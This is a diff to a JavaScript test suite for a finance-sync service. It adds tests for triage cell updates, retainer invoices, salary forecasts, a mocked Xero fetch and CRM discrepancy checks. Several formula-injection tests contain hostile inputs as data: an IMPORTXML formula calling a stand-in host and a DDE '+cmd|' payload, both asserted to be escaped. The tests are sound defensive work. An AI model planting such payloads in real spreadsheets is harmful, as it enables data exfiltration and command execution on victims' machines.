@@ -44,7 +44,10 @@ const { invalidateClientRelationalFinancialsCache } = await import("../../servic
 const { invalidateClientRelationalReconCache } = await import("../../services/relationalReconService.js");
 const { invalidateClientRelationalMasterCache } = await import("../../services/relationalMasterService.js");
 const { invalidateTenantKeyInfoCache, upsertTenantKeyInfo } = await import("../../services/tenantKeyInfoService.js");
-const { invalidateClientYmLookupsCache } = await import("../../services/relationalWorkspaceService.js");
+const {
+  invalidateClientYmLookupsCache,
+  saveSalaryForecastOverrideDirect,
+} = await import("../../services/relationalWorkspaceService.js");
 const { invalidateClientNativeCalcCache, loadNativeClientTabRecordsBatch } = await import("../../services/nativeClientCalcService.js");
 const { invalidateClientNativeMasterCompCache } = await import("../../services/nativeMasterComparisonService.js");
 const {
@@ -60,7 +63,15 @@ const { invalidatePrecomputedMemoryCache } = await import("../../services/triage
 const { memoryCache } = await import("../../services/cacheService.js");
 
 const { getToleranceValues, fetchJobRowsForDisplay } = await import("../../services/sharedHelpers.js");
-const { preloadClientRelationalJobsBundle } = await import("../../services/relationalJobsService.js");
+const {
+  preloadClientRelationalJobsBundle,
+  buildRelationalFormattedTabRowsFromBundle,
+  projectPhase8ModelToTabGrid,
+} = await import("../../services/relationalJobsService.js");
+const { handleGetRetainerJobs } = await import("../../services/retainers.js");
+const { saveIntegrationTokens } = await import("../../services/vaultService.js");
+const { buildAlertFingerprint } = await import("../../services/alertMemory.js");
+const { handleAnalyzeAlert } = await import("../../services/triageAnalyzerService.js");
 const {
   formulaAddsCellRef_,
   applyFormulaPreservingUpdates_,
@@ -102,6 +113,7 @@ const {
   applyBlankCodePipelineMatchesDirect,
 } = await import("../../services/relationalViewsService.js");
 const { toSheetDateFormat } = await import("../../utils/helpers.js");
+const { wrapSheetId } = await import("../../services/userPermissions.js");
 
 const triageApiHandler = (await import("../../pages/api/triage.js")).default;
 
@@ -591,7 +603,7 @@ test("Cat17.1: Triage Direct parity — canonical header fallback, inv2/inv3 ret
     masterSheetId: f.masterSheetId,
     clientName: f.clientName,
     option: {
-      writeTab: "Outgoings",
+      tabName: "Outgoings",
       cellUpdates: [
         { cell: "A18", value: "New Triage Contractor" },
         { cell: "B18", value: "Yes" },
@@ -641,7 +653,7 @@ test("Cat17.1: Triage Direct parity — canonical header fallback, inv2/inv3 ret
   noActReq._liveSessionUser = ADMIN_USER;
   await handleAnalyzeNoActionFlag(noActReq, noActRes, null);
   assert.equal(noActRes.statusCode, 200);
-  assert.equal(noActRes.jsonBody?.success, true);
+  assert.equal(noActRes.body?.success, true);
 
   // 7. API route create_job & update_cells with formula-injection sanitization
   const { req: apiReq, res: apiRes } = createMockReqRes({
@@ -679,6 +691,265 @@ test("Cat17.1: Triage Direct parity — canonical header fallback, inv2/inv3 ret
   const createdApiJob = h.supabase.__getRows("pulse_jobs").find((j) => j.job_name === "API Safe Job");
   assert.ok(createdApiJob, "API create_new persisted pulse_jobs row");
   assert.ok(!String(createdApiJob.customer_name || "").startsWith("="), "Formula injection neutralized");
+
+  // 8. Reviewer Finding 1: Outgoings formula injection preservation + legitimate apostrophe text
+  const ogInj19 = await applyTriageCellUpdatesDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      tabName: "Outgoings",
+      cellUpdates: [
+        { cell: "A19", value: '=IMPORTXML("http://bad.test","//a")' },
+        { cell: "B19", value: "Yes" },
+        { cell: "G19", value: "=100+200" },
+      ],
+    },
+    alert: { type: "expense", sheetName: "DirComp" },
+  });
+  assert.equal(ogInj19.success, true);
+  const row19 = h.supabase.__getRows("pulse_outgoing_items").find((it) => Number(it.sheet_row_num) === 19);
+  assert.equal(row19?.name, '\'=IMPORTXML("http://bad.test","//a")');
+  assert.equal(row19?.raw_scalars?.["0"], '\'=IMPORTXML("http://bad.test","//a")');
+  assert.equal(row19?.monthly_amounts?.["6"], "'=100+200");
+  assert.equal(row19?.custom_formulas?.["0"], undefined);
+  assert.equal(row19?.custom_formulas?.["6"], undefined);
+
+  const ogInj20 = await applyTriageCellUpdatesDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      tabName: "Outgoings",
+      cellUpdates: [
+        { cell: "A20", value: "=100+200" },
+        { cell: "A21", value: "' =1+1" },
+        { cell: "A22", value: "Acme's Ltd" },
+      ],
+    },
+    alert: { type: "expense", sheetName: "DirComp" },
+  });
+  assert.equal(ogInj20.success, true);
+  const row20 = h.supabase.__getRows("pulse_outgoing_items").find((it) => Number(it.sheet_row_num) === 20);
+  const row21 = h.supabase.__getRows("pulse_outgoing_items").find((it) => Number(it.sheet_row_num) === 21);
+  const row22 = h.supabase.__getRows("pulse_outgoing_items").find((it) => Number(it.sheet_row_num) === 22);
+  assert.equal(row20?.name, "'=100+200");
+  assert.equal(row20?.custom_formulas?.["0"], undefined);
+  assert.equal(row21?.name, "'=1+1");
+  assert.equal(row22?.name, "Acme's Ltd");
+
+  // 9. Challenger Bug 5 & Bug 5 minor: Fixed Retainer formula escaping & keptInv.raw_cells remains an Array
+  const keptInvAfter = h.supabase.__getRows("pulse_job_invoices").find((i) => i.id === keptInvId);
+  assert.equal(Array.isArray(keptInvAfter?.raw_cells), true, "deleteExtraJobAndAdjustInvoiceDirect preserves raw_cells Array");
+  assert.equal(keptInvAfter?.raw_cells?.[0], 1500);
+
+  const retFormulaCreate = await createTriageJobDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      matchType: "create_new",
+      newJobData: {
+        clientName: '=IMPORTXML("http://bad","//a")',
+        jobName: "=1+1",
+        projectCode: "=2+2",
+        projectType: "Retainer",
+        revenue: "1000",
+        startDate: "1-Nov-26",
+        endDate: "31-Dec-26",
+      },
+    },
+    alert: { type: "invoice" },
+  });
+  assert.equal(retFormulaCreate.handled, true);
+  assert.equal(retFormulaCreate.success, true);
+  const retFormulaJob = h.supabase.__getRows("pulse_jobs").find((j) => j.id === retFormulaCreate.jobUuid);
+  assert.equal(retFormulaJob?.customer_name, '\'=IMPORTXML("http://bad","//a")');
+  assert.equal(retFormulaJob?.job_name, "'=1+1");
+  assert.equal(retFormulaJob?.project_code, "'=2+2");
+  assert.equal(retFormulaJob?.custom_formulas?.["fg:0:0"], undefined);
+
+  // 10. Challenger Bug 4: Unpinned multi-row applyTriageCellUpdatesDirect shifts virtual AP2 to placedBaseRow
+  const unpRetId = makeSyntheticUuid(97091);
+  const unpInvId = makeSyntheticUuid(97092);
+  await h.supabase.from("pulse_jobs").insert({
+    ...job1,
+    id: unpRetId,
+    sort_order: 99,
+    sheet_row_num: null,
+    sheet_child_row_count: 2,
+    customer_name: "Unpinned Ret Co",
+    job_name: "Unpinned Multi Retainer",
+    project_code: "UNP-RET-9",
+    revenue: 3000,
+    job_type: "Retainer",
+    raw_scalars: {},
+    custom_formulas: {},
+    extra_fields: {},
+  });
+  await h.supabase.from("pulse_job_invoices").insert({
+    id: unpInvId,
+    client_id: f.clientId,
+    client_name: f.clientName,
+    job_id: unpRetId,
+    row_offset: 0,
+    slot_index: 0,
+    slot_order: 0,
+    is_placeholder: false,
+    amount: 1000,
+    invoice_ref: "INV-UNP-RET",
+    send_date: "15-Nov-26",
+    days_to_pay: 30,
+    status: "Sent",
+    of_which_recharged: 0,
+    cost_month: "",
+    raw_cells: [1000, "INV-UNP-RET", "15-Nov-26", 30, "Sent", 0, ""],
+    custom_formulas: {},
+    field_formulas: {},
+    cell_notes: {},
+    field_notes: {},
+  });
+  const unpCellRes = await applyTriageCellUpdatesDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      jobUuid: unpRetId,
+      jobName: "Unpinned Multi Retainer",
+      tabName: "Confirmed",
+      cellUpdates: [{ cell: "AP2", value: 1250 }],
+    },
+    alert: { type: "invoice", sheetName: "InvComp", summary: { invoiceNo: "INV-UNP-RET", amount: 1250, status: "Sent" } },
+  });
+  assert.equal(unpCellRes.handled, true);
+  assert.equal(unpCellRes.success, true);
+  assert.equal(unpCellRes.cellsWritten, 1);
+  const unpJobAfter = h.supabase.__getRows("pulse_jobs").find((j) => j.id === unpRetId);
+  const unpInvAfter = h.supabase.__getRows("pulse_job_invoices").find((i) => i.id === unpInvId);
+  assert.equal(unpJobAfter?.sheet_row_num, null, "Unpinned job keeps sheet_row_num === null");
+  assert.equal(unpInvAfter?.amount, 1250, "Unpinned job parent invoice row_offset=0 updated to 1250");
+
+  const unpBundle = await preloadClientRelationalJobsBundle(f.clientName, { includeConfirmed: true, includePipeline: false });
+  buildRelationalFormattedTabRowsFromBundle(unpBundle, "Confirmed");
+  let unpPlacedRow = null;
+  for (const [k, j] of (unpBundle?.relLookup?.jobsByTabAndRow || new Map()).entries()) {
+    if (k.startsWith("confirmed:") && j?.id === unpRetId) {
+      const rNum = parseInt(k.slice("confirmed:".length), 10);
+      if (Number.isInteger(rNum) && rNum >= 2) {
+        unpPlacedRow = rNum;
+        break;
+      }
+    }
+  }
+  assert.ok(unpPlacedRow && unpPlacedRow > 2, `Expected unpinned job placedBaseRow > 2 (got ${unpPlacedRow})`);
+  const unpPlacedRes = await applyTriageCellUpdatesDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      jobUuid: unpRetId,
+      jobName: "Unpinned Multi Retainer",
+      tabName: "Confirmed",
+      cellUpdates: [{ cell: `AP${unpPlacedRow}`, value: 1350 }],
+    },
+    alert: { type: "invoice", sheetName: "InvComp", summary: { invoiceNo: "INV-UNP-RET", amount: 1350, status: "Sent" } },
+  });
+  assert.equal(unpPlacedRes.handled, true);
+  assert.equal(unpPlacedRes.success, true);
+  assert.equal(unpPlacedRes.cellsWritten, 1);
+  assert.equal(h.supabase.__getRows("pulse_job_invoices").find((i) => i.id === unpInvId)?.amount, 1350);
+
+  // 11. Challenger Bug 2: Confirmed applyTriageCellUpdatesDirect preserves leading "'" formula escapes in pulse_jobs, pulse_job_invoices, pulse_job_expenses
+  const formJobId = makeSyntheticUuid(97095);
+  const formInvId = makeSyntheticUuid(97096);
+  const formExpId = makeSyntheticUuid(97097);
+  await h.supabase.from("pulse_jobs").insert({
+    ...job1,
+    id: formJobId,
+    sort_order: 2,
+    sheet_row_num: 2,
+    sheet_child_row_count: 0,
+    customer_name: "Safe Co",
+    job_name: "Safe Job",
+    project_code: "SAFE-2",
+    revenue: 2000,
+    raw_scalars: {},
+    custom_formulas: {},
+    extra_fields: {},
+  });
+  await h.supabase.from("pulse_job_invoices").insert({
+    id: formInvId,
+    client_id: f.clientId,
+    client_name: f.clientName,
+    job_id: formJobId,
+    row_offset: 0,
+    slot_index: 0,
+    slot_order: 0,
+    is_placeholder: false,
+    amount: 2000,
+    invoice_ref: "INV-SAFE-2",
+    send_date: "15-Nov-26",
+    days_to_pay: 30,
+    status: "Sent",
+    of_which_recharged: 0,
+    cost_month: "",
+    raw_cells: [2000, "INV-SAFE-2", "15-Nov-26", 30, "Sent", 0, ""],
+    custom_formulas: {},
+    field_formulas: {},
+    cell_notes: {},
+    field_notes: {},
+  });
+  await h.supabase.from("pulse_job_expenses").insert({
+    id: formExpId,
+    client_id: f.clientId,
+    client_name: f.clientName,
+    job_id: formJobId,
+    row_offset: 0,
+    slot_index: 0,
+    slot_order: 0,
+    is_placeholder: false,
+    description: "Safe Exp",
+    amount: 100,
+    vat_applicable: "Yes",
+    received_date: "15-Nov-26",
+    days_to_pay: 30,
+    status: "Paid",
+    external_app_id: "EXP-SAFE-2",
+    raw_cells: ["Safe Exp", 100, "Yes", "15-Nov-26", 30, "Paid", "EXP-SAFE-2"],
+    custom_formulas: {},
+    field_formulas: {},
+    cell_notes: {},
+    field_notes: {},
+  });
+  // Ensure job1 is not also pinned at row 2 so row 2 resolves unambiguously to formJobId
+  await h.supabase.from("pulse_jobs").update({ sheet_row_num: 12 }).eq("id", job1.id);
+
+  const confFormulaRes = await applyTriageCellUpdatesDirect({
+    clientSheetId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    option: {
+      jobUuid: formJobId,
+      tabName: "Confirmed",
+      cellUpdates: [
+        { cell: "A2", value: "Acme's Ltd" },
+        { cell: "B2", value: '=IMPORTXML("http://bad","//a")' },
+        { cell: "AQ2", value: "' =1+1" },
+        { cell: "BX2", value: "+cmd|'/C calc'!A0" },
+      ],
+    },
+    alert: { type: "invoice", sheetName: "InvComp", summary: { invoiceNo: "INV-SAFE-2", amount: 2000, status: "Sent" } },
+  });
+  assert.equal(confFormulaRes.handled, true);
+  assert.equal(confFormulaRes.success, true);
+  const formJobAfter = h.supabase.__getRows("pulse_jobs").find((j) => j.id === formJobId);
+  const formInvAfter = h.supabase.__getRows("pulse_job_invoices").find((i) => i.id === formInvId);
+  const formExpAfter = h.supabase.__getRows("pulse_job_expenses").find((e) => e.id === formExpId);
+  assert.equal(formJobAfter?.customer_name, "Acme's Ltd", "Legitimate apostrophe preserved cleanly");
+  assert.equal(formJobAfter?.job_name, '\'=IMPORTXML("http://bad","//a")', "Confirmed B2 formula escape preserved");
+  assert.equal(formInvAfter?.invoice_ref, "'=1+1", "Confirmed AQ2 formula escape preserved");
+  assert.equal(formExpAfter?.description, "'+cmd|'/C calc'!A0", "Confirmed BX2 formula escape preserved in description");
+  assert.equal(formExpAfter?.raw_cells?.[0], "'+cmd|'/C calc'!A0", "Confirmed BX2 formula escape preserved in raw_cells[0]");
 
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.1 must make 0 Google Sheets API calls");
 });
@@ -801,15 +1072,11 @@ test("Cat17.2: Proactive Checks parity — handleClassifyPLCategory relational M
 
   const { req: salReq, res: salRes } = createMockReqRes({
     method: "POST",
-    headers: {
-      origin: "http://localhost:3000",
-      host: "localhost:3000",
-    },
     body: {
       action: "resolve_salary_forecast_mismatch",
       clientName: f.clientName,
-      clientSheetId: f.clientSheetId,
-      masterSheetId: f.masterSheetId,
+      clientSheetId: wrapSheetId(f.clientSheetId),
+      masterSheetId: wrapSheetId(f.masterSheetId),
       sheetRow: slotlessAlert.sheetRow,
       employeeUuid: slotlessAlert.employeeUuid,
       employeeName: slotlessAlert.employeeName,
@@ -823,10 +1090,72 @@ test("Cat17.2: Proactive Checks parity — handleClassifyPLCategory relational M
   salReq._liveSessionUser = MANAGER_USER;
   await triageApiHandler(salReq, salRes);
   assert.equal(salRes.statusCode, 200);
-  assert.equal(salRes.jsonBody?.success, true);
+  assert.equal(salRes.body?.success, true);
   const empAfter = h.supabase.__getRows("pulse_employees").find((e) => e.id === slotlessEmpId);
   assert.equal(empAfter.monthly_ym_overrides?.["2025-05:salary"], 0, "Slotless employee zeroed out via employeeUuid + monthKey");
   assert.ok(may25Start instanceof Date);
+
+  // 5. Challenger Bug 3: Slotless update_start_date & saveSalaryForecastOverrideDirect
+  const { req: salStartReq, res: salStartRes } = createMockReqRes({
+    method: "POST",
+    body: {
+      action: "resolve_salary_forecast_mismatch",
+      clientName: f.clientName,
+      clientSheetId: wrapSheetId(f.clientSheetId),
+      masterSheetId: wrapSheetId(f.masterSheetId),
+      sheetRow: null,
+      employeeUuid: slotlessEmpId,
+      employeeName: "Slotless Forecast Staff",
+      newStartDate: "2025-06-01",
+      resolutionAction: "update_start_date",
+    },
+    sessionUser: MANAGER_USER,
+  });
+  salStartReq._liveSessionUser = MANAGER_USER;
+  await triageApiHandler(salStartReq, salStartRes);
+  assert.equal(salStartRes.statusCode, 200);
+  assert.equal(salStartRes.body?.success, true);
+  assert.equal(salStartRes.body?.formattedStartDate, "1-Jun-25");
+  const empAfterStart = h.supabase.__getRows("pulse_employees").find((e) => e.id === slotlessEmpId);
+  assert.equal(empAfterStart?.start_date, "01/06/2025");
+  assert.equal(empAfterStart?.sheet_row_num, null);
+
+  const fcSlotlessRes = await saveSalaryForecastOverrideDirect({
+    masterSheetId: f.masterSheetId,
+    clientSheetId: f.clientSheetId,
+    clientName: f.clientName,
+    sheetRow: null,
+    employeeUuid: slotlessEmpId,
+    monthKeys: ["2025-07"],
+    salaryAmount: 3500,
+    sessionUserEmail: MANAGER_USER.email,
+  });
+  assert.equal(fcSlotlessRes.handled, true);
+  assert.equal(fcSlotlessRes.success, true);
+  assert.equal(fcSlotlessRes.sheetRow, null);
+  const empAfterFc = h.supabase.__getRows("pulse_employees").find((e) => e.id === slotlessEmpId);
+  assert.equal(empAfterFc?.monthly_ym_overrides?.["2025-07:salary"], 3500);
+
+  // 6. Reviewer Finding 2: needsOutgoingsProvision succeeds with blank client_sheet_id
+  await h.supabase.from("clients").update({ client_sheet_id: "" }).eq("id", f.clientId);
+  clearAllCaches();
+  const clsBlankSheet = await handleClassifyPLCategory(null, {
+    clientName: f.clientName,
+    categoryName: "430 - Blank Sheet Expense",
+    classification: "delivery_expense",
+    masterSheetId: f.masterSheetId,
+    clientSheetId: "",
+    userEmail: ADMIN_USER.email,
+    isAdmin: true,
+  });
+  assert.equal(clsBlankSheet.success, true);
+  assert.equal(clsBlankSheet.handledRelational, true);
+  assert.ok(
+    h.supabase.__getRows("pulse_outgoing_items").some(
+      (it) => it.section === "expense" && String(it.name || "").includes("Blank Sheet Expense")
+    ),
+    "needsOutgoingsProvision inserts category into pulse_outgoing_items even with blank client_sheet_id"
+  );
 
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.2 must make 0 Google Sheets API calls");
 });
@@ -890,9 +1219,42 @@ test("Cat17.3: saveClientBlueprintCellRangeDirect_ positional args preservation 
   assert.ok(coaRes.categories.includes("405 - Cloud Hosting"));
   assert.ok(!h.supabase.__getRows("pulse_client_tab_blueprints").some((b) => b.tab_name === "KeyInfo"));
 
-  // Also ensure refreshNativeChartOfAccounts early skip when pure_relational does not write KeyInfo blueprint
-  const errCtx = await refreshNativeChartOfAccounts(null, f.clientName).catch((e) => ({ caught: e.message }));
-  assert.ok(errCtx, "refreshNativeChartOfAccounts executed cleanly");
+  // Also ensure refreshNativeChartOfAccounts runs end-to-end via vault + fetch without KeyInfo blueprint write
+  const prevEncKey = process.env.INTEGRATION_ENCRYPTION_KEY;
+  const prevFetch = globalThis.fetch;
+  try {
+    process.env.INTEGRATION_ENCRYPTION_KEY = "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef";
+    await saveIntegrationTokens({
+      clientKey: f.clientName,
+      clientName: f.clientName,
+      masterSheetId: f.masterSheetId,
+      tool: "xero",
+      tokens: { accessToken: "mock-xero-tok", refreshToken: "mock-xero-ref", expiresIn: 1800 },
+      metadata: { tenantId: "tenant-xero-1", tenantName: "Mock Org" },
+    });
+    globalThis.fetch = async () => ({
+      ok: true,
+      status: 200,
+      headers: new Headers({ "content-type": "application/json" }),
+      async text() {
+        return JSON.stringify({
+          Accounts: [
+            { Code: "200", Name: "Sales" },
+            { Code: "405", Name: "Cloud Hosting" },
+          ],
+        });
+      },
+    });
+    const coaLive = await refreshNativeChartOfAccounts(null, f.clientName);
+    assert.equal(coaLive.success, true);
+    assert.ok(coaLive.categories.includes("405 - Cloud Hosting"));
+    const tkiCoa = h.supabase.__getRows("tenant_key_info")[0];
+    assert.ok(tkiCoa?.chart_of_accounts?.includes("405 - Cloud Hosting"));
+  } finally {
+    if (prevEncKey === undefined) delete process.env.INTEGRATION_ENCRYPTION_KEY;
+    else process.env.INTEGRATION_ENCRYPTION_KEY = prevEncKey;
+    globalThis.fetch = prevFetch;
+  }
   assert.ok(!h.supabase.__getRows("pulse_client_tab_blueprints").some((b) => b.tab_name === "KeyInfo"));
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.3 must make 0 Google Sheets API calls");
 });
@@ -1053,6 +1415,24 @@ test("Cat17.6: Expense Automator & Outgoings Sync with sheets=null and blank cli
       224: { 0: "Total other expenses" },
     },
   };
+  f.tables.pulse_master_sync_configs[0].pl_headers = ["Account", "Category", "", "", "", "", "", "Nov 26"];
+  f.tables.accounting_pl_lines = [
+    {
+      id: makeSyntheticUuid(97350),
+      client_id: f.clientId,
+      client_name: f.clientName,
+      source_tab: "PLFromApp",
+      sheet_row_num: 2,
+      sort_order: 1,
+      account_name: "600 - Office",
+      raw_row: ["600 - Office", "Overheads", "", "", "", "", "", 500],
+    },
+  ];
+  f.tables.pulse_master_sync_configs[0].script_properties = {
+    PL_TXN_FINGERPRINTS: JSON.stringify({
+      "2026-11": { count: 0, netSum: 0, catSig: "", depChecked: true, lastCheckedAt: Date.now() },
+    }),
+  };
   const h = makeStrictHarness(f);
   const ctx = await resolveSupabaseSheetContext({ clientName: f.clientName });
 
@@ -1096,6 +1476,31 @@ test("Cat17.7: runNativeMasterSync flag concurrency (catch clearInFlightFlagsSaf
   await ensureFreshMasterComparisons(null, { clientName: f.clientName, maxAgeMs: 0 });
   const discRows = h.supabase.__getRows("pulse_discrepancies");
   assert.ok(discRows.length > 0, "ensureFreshMasterComparisons refreshed pulse_discrepancies without sheets");
+
+  // Success-path concurrent flags merge in runNativeMasterSync via onProgress({ stage: "done" })
+  const syncRes = await runNativeMasterSync({
+    sheets: null,
+    clientName: f.clientName,
+    syncType: "invoice",
+    onProgress: async (evt) => {
+      if (evt?.stage === "done") {
+        const cur = h.supabase.__getRows("sync_schedules")[0];
+        if (cur) {
+          await h.supabase
+            .from("sync_schedules")
+            .update({ flags: { ...(cur.flags || {}), concurrent_flag: "mid_sync_ok" } })
+            .eq("client_name", f.clientName);
+        }
+      }
+    },
+  });
+  assert.equal(syncRes?.syncType, "invoice");
+  const schedAfterOk = h.supabase.__getRows("sync_schedules")[0];
+  assert.equal(schedAfterOk.flags?.in_flight_since, null, "success path cleared in_flight_since");
+  assert.equal(schedAfterOk.flags?.in_flight_seqs, null, "success path cleared in_flight_seqs");
+  assert.equal(schedAfterOk.flags?.pre_existing_flag, "preserve_me", "success path preserved pre_existing_flag");
+  assert.equal(schedAfterOk.flags?.concurrent_flag, "mid_sync_ok", "success path preserved concurrent_flag");
+
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.7 must make 0 Google Sheets API calls");
 });
 
@@ -1199,10 +1604,13 @@ test("Cat17.9: Relational Comparison Engine (Inv/Dir/CRM) + unpinned job_id + te
   const ctx = await resolveSupabaseSheetContext({ clientName: f.clientName });
 
   await computeAndPersistRelationalDiscrepancies(ctx, { domains: ["inv", "dir", "crm"], source: "db" });
-  const invDisc = await loadRelationalDiscrepancies(ctx, { domain: "inv", onlyFlagged: true, bypassCache: true });
+  const invDisc = await loadRelationalDiscrepancies(ctx, { domain: "inv", side: "app_vs_pulse", onlyFlagged: true, bypassCache: true });
   const unpDisc = invDisc.rows.find((r) => r.job_id === unpinnedJobId);
   assert.ok(unpDisc, `Unpinned pure_relational job resolved job_id in pulse_discrepancies (${JSON.stringify(invDisc.rows)})`);
-  assert.ok(Number(unpDisc.sheet_row_num) >= 2, "Unpinned job received positive sheet_row_num >= 2");
+  assert.ok(
+    Number(unpDisc.pulse_snapshot?.matchedDashRows?.[0]?.invCompRow) >= 6,
+    "Unpinned job matched ConfCalcs/InvDashList into pulse_discrepancies"
+  );
 
   const batch = await serializeRelationalComparisonsBatch(ctx, ["InvComp", "DirComp", "CRMComp"]);
   assert.ok(Array.isArray(batch?.InvComp) && Array.isArray(batch?.DirComp) && Array.isArray(batch?.CRMComp));
@@ -1210,6 +1618,136 @@ test("Cat17.9: Relational Comparison Engine (Inv/Dir/CRM) + unpinned job_id + te
   assert.equal(typeof evaluateRelationalInvDomain, "function");
   assert.equal(typeof evaluateRelationalDirDomain, "function");
   assert.equal(typeof evaluateRelationalCrmDomain, "function");
+
+  // Unchallenged Area #1: CRMComp resolves job_id for unpinned Pipeline job
+  const crmCompSeed = Array.from({ length: 6 }, () => new Array(215).fill(""));
+  crmCompSeed[1][0] = 60;
+  crmCompSeed[1][1] = "Pipeline";
+  crmCompSeed[1][2] = 44000;
+  crmCompSeed[1][4] = true;
+  crmCompSeed[4][0] = "Project code";
+  crmCompSeed[4][1] = "Client";
+  crmCompSeed[4][2] = "Job name";
+  crmCompSeed[4][3] = "Revenue (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][4] = "Direct costs (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][5] = "Start date";
+  crmCompSeed[4][6] = "End date";
+  crmCompSeed[4][7] = "% likel.";
+  crmCompSeed[4][8] = "Project / retainer";
+  crmCompSeed[4][9] = "VAT?";
+  crmCompSeed[4][23] = "Client";
+  crmCompSeed[4][24] = "Job name";
+  crmCompSeed[4][25] = "Project code";
+  crmCompSeed[4][26] = "Revenue (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][27] = "Direct costs (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][28] = "Start date";
+  crmCompSeed[4][29] = "End date";
+  crmCompSeed[4][30] = "% likel.";
+  crmCompSeed[4][31] = "Status";
+  crmCompSeed[4][32] = "Project / retainer";
+  for (let c = 0; c < 10; c++) {
+    crmCompSeed[4][40 + c] = crmCompSeed[4][c];
+    crmCompSeed[4][150 + c] = crmCompSeed[4][c];
+  }
+  crmCompSeed[4][116] = "Client";
+  crmCompSeed[4][117] = "Job name";
+  crmCompSeed[4][118] = "Project code";
+  crmCompSeed[4][119] = "Revenue (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][120] = "Direct costs (Proj total / Ongoing pm) - excl VAT";
+  crmCompSeed[4][121] = "Start date";
+  crmCompSeed[4][122] = "End date";
+  crmCompSeed[4][123] = "% likel.";
+  crmCompSeed[4][124] = "Copied to confirmed tab?";
+  crmCompSeed[4][127] = "Project / retainer";
+  crmCompSeed[4][128] = "VAT?";
+  for (let c = 0; c < 13; c++) crmCompSeed[4][135 + c] = crmCompSeed[4][116 + c];
+
+  const crmListSeed = Array.from({ length: 4 }, () => new Array(145).fill(""));
+  crmListSeed[1][0] = "Other";
+  crmListSeed[1][27] = "Client";
+  crmListSeed[1][28] = "Job name";
+  crmListSeed[1][29] = "Project code";
+  crmListSeed[1][30] = "Revenue";
+  crmListSeed[1][31] = "Direct costs";
+  crmListSeed[1][32] = "Start date";
+  crmListSeed[1][33] = "End date";
+  crmListSeed[1][34] = "Likelihood";
+  crmListSeed[1][35] = "Status";
+  crmListSeed[1][36] = "Project / retainer";
+  crmListSeed[1][107] = "Likelihood 100%";
+  const pipeListHdrs = [
+    "Client", "Job name", "Project code",
+    "Revenue (Proj total / Ongoing pm) - excl VAT",
+    "Direct costs (Proj total / Ongoing pm) - excl VAT",
+    "Start date", "End date", "% likel.", "Status", "Project / retainer",
+  ];
+  for (let hi = 0; hi < pipeListHdrs.length; hi++) crmListSeed[2][124 + hi] = pipeListHdrs[hi];
+
+  await h.supabase
+    .from("pulse_master_sync_configs")
+    .update({
+      crm_raw_headers: [
+        "Client", "Job name", "Project code", "Revenue", "Direct costs",
+        "Start date", "End date", "Likelihood", "Status", "Project / retainer",
+      ],
+      crm_list_config: { headerRows: crmListSeed },
+      crm_comp_controls: { headerRows: crmCompSeed },
+    })
+    .eq("client_id", f.clientId);
+
+  const unpPipeJobId = makeSyntheticUuid(97450);
+  await h.supabase.from("pulse_jobs").insert({
+    id: unpPipeJobId,
+    client_id: f.clientId,
+    client_name: f.clientName,
+    tab_type: "pipeline",
+    sort_order: 2,
+    sheet_row_num: null,
+    sheet_child_row_count: 0,
+    customer_name: "Pipe Unpinned Co",
+    job_name: "Pipe Unpinned Job",
+    project_code: "PIPE-UNP",
+    revenue: 9999,
+    direct_costs: 0,
+    vat_applicable: "Yes",
+    job_type: "Project",
+    start_date: "15-Nov-26",
+    end_date: "30-Nov-26",
+    likelihood_pct: 0.5,
+    copied_to_confirmed: "",
+    raw_scalars: {},
+    custom_formulas: {},
+    extra_fields: {},
+    cell_notes: {},
+    field_formulas: {},
+    field_notes: {},
+  });
+  await h.supabase.from("crm_deals_raw").insert({
+    id: makeSyntheticUuid(97451),
+    client_id: f.clientId,
+    client_name: f.clientName,
+    external_id: "deal-unp-pipe",
+    deal_name: "Pipe Unpinned Job",
+    company_name: "Pipe Unpinned Co",
+    project_code: "PIPE-UNP",
+    revenue: 5000,
+    direct_costs: 0,
+    sort_order: 1,
+    raw_row: ["Pipe Unpinned Co", "Pipe Unpinned Job", "PIPE-UNP", 5000, 0, 46341, 46356, 0.5, "Open", "Project"],
+  });
+  clearAllCaches();
+  await computeAndPersistRelationalDiscrepancies(ctx, { domains: ["inv", "dir", "crm"], source: "db" });
+  const crmFlagged = await loadRelationalDiscrepancies(ctx, {
+    domain: "crm",
+    crmMode: "Pipeline",
+    onlyFlagged: true,
+    bypassCache: true,
+  });
+  const appSide = (crmFlagged?.rows || []).find((r) => r.side === "app_vs_pulse" && r.job_id === unpPipeJobId);
+  const pulseSide = (crmFlagged?.rows || []).find((r) => r.side === "pulse_vs_app" && r.job_id === unpPipeJobId);
+  assert.ok(appSide && appSide.discrepancy_flags?.revenueMismatch === true, "CRMComp app_vs_pulse resolved unpinned Pipeline job_id");
+  assert.ok(pulseSide && pulseSide.discrepancy_flags?.revenueMismatch === true, "CRMComp pulse_vs_app resolved unpinned Pipeline job_id");
+
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.9 must make 0 Google Sheets API calls");
 });
 
@@ -1447,7 +1985,64 @@ test("Cat17.12: M1 latent fixes — pulse_retainer_periods overflow row_offset &
   assert.equal(bundle.relLookup.retainerPeriodsByJobOffset.get(`${retJobId}:2`)?.id, p0Id, "Overflow row offset 2 maps to period 0");
   assert.equal(bundle.relLookup.retainerPeriodsByJobOffset.get(`${retJobId}:3`)?.id, p1Id, "Period 1 shifts to row_offset 3");
 
